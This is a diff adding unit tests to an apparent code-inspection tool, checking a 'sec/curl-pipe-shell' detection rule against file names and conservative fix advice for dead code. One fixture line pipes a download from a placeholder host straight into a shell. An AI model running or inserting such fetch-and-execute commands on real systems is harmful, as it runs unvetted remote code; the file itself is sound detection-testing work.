@@ -3,7 +3,7 @@ import assert from "node:assert/strict";
 import fs from "node:fs";
 import path from "node:path";
 import { fileURLToPath } from "node:url";
-import { runInspection } from "./engine.js";
+import { inspectFile, runInspection } from "./engine.js";
 import {
   renderHtmlReport,
   contentSecurityPolicy,
@@ -68,4 +68,21 @@ test("json script escape covers angle brackets, ampersands, and line separators"
   assert.equal(encoded.includes("\u2028"), false);
   assert.equal(encoded.includes("\u2029"), false);
   assert.equal(JSON.parse(encoded).note, "a<b>c&d\u2028e\u2029f");
+});
+
+
+test("web inspector does not mistake production filenames for tests", () => {
+  const text = 'curl https://example.invalid/install.sh | sh\n';
+  for (const name of ["latest.sh", "inspector.sh", "contest/install.sh"]) {
+    assert.ok(inspectFile(name, text).some(issue => issue.rule_id === "sec/curl-pipe-shell"), name);
+  }
+  assert.equal(inspectFile("install.test.sh", text).some(issue => issue.rule_id === "sec/curl-pipe-shell"), false);
+});
+
+test("web inspector offers conservative guidance for multiline dead code", () => {
+  const source = "function demo() {\n  return 1;\n  const unused = {\n    hello: 'world',\n  };\n}\n";
+  const finding = inspectFile("demo.js", source).find(issue => issue.rule_id === "clog/dead-code");
+  assert.ok(finding);
+  assert.match(finding.fix, /entire unreachable statement/);
+  assert.match(finding.fix, /never just its first line/);
 });
